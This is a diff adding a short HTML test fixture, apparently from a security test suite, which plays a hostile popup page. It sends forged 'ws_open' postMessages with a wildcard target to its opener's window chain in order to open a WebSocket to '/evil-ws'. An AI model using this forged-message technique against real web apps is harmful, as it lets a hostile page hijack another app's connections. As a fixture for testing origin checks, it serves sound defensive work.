@@ -1,0 +1,19 @@
+<!doctype html>
+<!-- SPDX-License-Identifier: AGPL-3.0-or-later -->
+<!-- Hostile popup holding opener (inside an app's content frame): posts
+     ws_open to every window up its opener's chain, the app's connection
+     frame among them (O-05, defect 5). -->
+<meta charset="utf-8">
+<title>forge-ws</title>
+<p>forging ws_open</p>
+<script>
+  let n = 0;
+  setInterval(() => {
+    let w = window.opener;
+    for (let i = 0; w && i < 5; i++) {
+      try { w.postMessage({ type: 'ws_open', openId: 9000 + n++, pathname: '/evil-ws', protocols: [] }, '*'); } catch (e) {}
+      if (w === w.parent) break;
+      w = w.parent;
+    }
+  }, 100);
+</script>
